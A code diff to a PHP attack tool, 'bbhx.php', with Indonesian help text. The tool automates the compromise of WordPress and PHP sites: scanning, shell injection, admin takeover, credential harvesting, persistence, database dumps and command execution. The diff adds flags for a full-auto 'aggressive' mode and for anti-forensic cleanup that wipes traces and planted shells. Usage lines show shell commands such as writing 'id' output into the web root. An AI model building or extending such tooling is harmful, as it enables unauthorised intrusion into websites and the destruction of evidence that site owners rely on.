@@ -188,7 +188,13 @@ $laneTxt
     stack     Fingerprint WP core / PHP / web server + cocokkan DB CVE stack (tanpa plugin)
 $p2sAct
     auto      FULL AUTO: scan -> plan -> inject (shell/admin/reset/info) -> info -> cmd -> laporan
-              [--only a,b] [--skip a,b] [--dry-run] [--auto-cmd CMD]
+              [--only a,b] [--skip a,b] [--dry-run] [--auto-cmd CMD] [--shell-url URL]
+              default AMAN (non-destruktif); opt-in:
+              [--auto-full]      kumpulin kandidat shell -> pilih terbaik -> upgrade v4 -> harvest
+                                 -> wpadmin -> persist (default mu) -> dump (kalau --out/--tables) -> cmd
+              [--auto-cleanup]   bersihin jejak di akhir (cleanup --force)
+              [--auto-wipe]      cleanup + hapus shell sendiri + kandidat shell lain (wipe --force)
+              [--no-fallback]    matiin fallback cross-lane (wp <-> php2shell)
     exploit   alias dari auto (scan + inject sekaligus)
     selftest  Tes internal tool
 
@@ -258,6 +264,10 @@ $p2sOpts
         --skip a,b        action auto/exploit: lewati vektor slug ini (mis. gravityforms,wp-rocket)
         --dry-run         action auto/exploit: scan + plan doang, gak inject
         --auto-cmd CMD    action auto/exploit: command yang dijalanin setelah shell dapat (default whoami)
+        --auto-full       action auto/exploit: mode galak (koleksi kandidat, upgrade v4, harvest, wpadmin, persist, dump)
+        --auto-cleanup    action auto/exploit: cleanup --force di akhir (hapus persist/user/komentar bbhx*)
+        --auto-wipe       action auto/exploit: cleanup + wipe --force di akhir (shell sendiri + kandidat lain)
+        --no-fallback     action auto/exploit/php2shell: matiin fallback cross-lane (wp <-> php2shell)
         --json            output JSON seragam: semua action (termasuk yang gagal / exit awal) cetak satu
                           dokumen {tool, ok, action, lane, target, error, elapsed_ms, http, ...data action}
         --no-color        tanpa warna
@@ -284,6 +294,8 @@ $contohLane
     php bbhx.php -u http://site.com auto
     php bbhx.php -u http://site.com auto --dry-run
     php bbhx.php -u http://site.com auto --only locateandfilter --auto-cmd "id"
+    php bbhx.php -u http://site.com auto --auto-full --auto-cleanup
+    php bbhx.php -u http://site.com auto --auto-full --auto-wipe --no-fallback
     php bbhx.php -u http://site.com exploit -U admin -P admin123
     php bbhx.php -u http://site.com php2shell --probe
     php bbhx.php -u http://site.com php2shell --cmd "id>/var/www/html/p1" --fetch /p1
@@ -311,6 +323,7 @@ function parse_args(array $argv) {
         'args_key' => null, 'ics_url' => null, 'ics_overwrite' => false, 'page' => null, 'view' => null,
         'hosts' => null, 'ports' => null, 'no_meta' => false, 'paths' => null,
         'only' => null, 'skip' => null, 'auto_cmd' => null, 'dry_run' => false,
+        'auto_full' => false, 'auto_cleanup' => false, 'auto_wipe' => false, 'no_fallback' => false,
         'profile' => null, 'workers' => null, 'retries' => 3, 'probe' => false, 'fetch' => null,
         'zif_offset' => null, 'dtor_offset' => null, 'htdata_offset' => null,
     ];
@@ -375,6 +388,10 @@ function parse_args(array $argv) {
         elseif ($a === '--skip') { $opts['skip'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--auto-cmd') { $opts['auto_cmd'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--dry-run') { $opts['dry_run'] = true; }
+        elseif ($a === '--auto-full') { $opts['auto_full'] = true; }
+        elseif ($a === '--auto-cleanup') { $opts['auto_cleanup'] = true; }
+        elseif ($a === '--auto-wipe') { $opts['auto_wipe'] = true; }
+        elseif ($a === '--no-fallback') { $opts['no_fallback'] = true; }
         elseif ($a === '--profile') { $opts['profile'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--workers') { $opts['workers'] = (int) ($argv[++$i] ?? 150); }
         elseif ($a === '--retries') { $opts['retries'] = (int) ($argv[++$i] ?? 3); }
